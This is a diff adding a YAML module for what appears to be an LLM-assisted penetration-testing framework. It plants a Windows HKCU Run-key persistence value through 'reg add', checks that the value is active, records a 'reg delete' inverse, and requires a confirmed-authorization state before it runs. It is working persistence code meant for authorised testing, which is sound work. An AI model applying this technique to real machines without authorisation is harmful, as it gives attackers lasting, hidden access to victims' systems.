@@ -1,0 +1,87 @@
+id: persist-run-key
+match:
+  goal_type: [post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+    - os-windows
+notes: "Windows HKCU Run key on authorized {host}. Adds only the forge-{task_id} value from the validated {run_key_command}, prints an inverse that deletes that value, and does not download a file."
+vars: [run_key_command]
+noise: 3
+entry: low-priv-creds
+produces:
+  - persistence
+reversible: true
+preconditions:
+  - target-authorization-confirmed
+  - code-exec
+  - os-windows
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        for b in bash reg grep timeout; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v reg >/dev/null 2>&1; then
+          echo "skip=persist-run-key missing=reg"
+          exit 0
+        fi
+      guard_tools: "bash reg grep timeout"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        name="forge-{task_id}"
+        key='HKCU\Software\Microsoft\Windows\CurrentVersion\Run'
+        printf '%s\n' 'inverse_json={"action":"add HKCU Run value forge-{task_id}","inverse":"reg delete HKCU/Software/Microsoft/Windows/CurrentVersion/Run /v forge-{task_id} /f","target":"runkey:forge-{task_id}"}'
+        if ! command -v reg >/dev/null 2>&1; then
+          echo "skip=persist-run-key missing=reg"
+          exit 0
+        fi
+        if reg query "$key" /v "$name" >/dev/null 2>&1; then
+          echo "run_key=present name=$name"
+          exit 0
+        fi
+        if reg add "$key" /v "$name" /t REG_SZ /d "{run_key_command}" /f >/dev/null 2>&1; then
+          echo "run_key=created name=$name"
+        else
+          echo "run_key=create_failed name=$name"
+        fi
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 40
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        name="forge-{task_id}"
+        key='HKCU\Software\Microsoft\Windows\CurrentVersion\Run'
+        if command -v reg >/dev/null 2>&1 && reg query "$key" /v "$name" >/dev/null 2>&1; then
+          echo "run_key_verify=active name=$name"
+        else
+          echo "run_key_verify=absent name=$name"
+        fi
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
+  - tool: bash
+    transport: local
+    params:
+      handoff: planner
+      objective: 'Decide whether the forge-{task_id} HKCU Run value on {host} stays. The recorded inverse deletes only that value.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
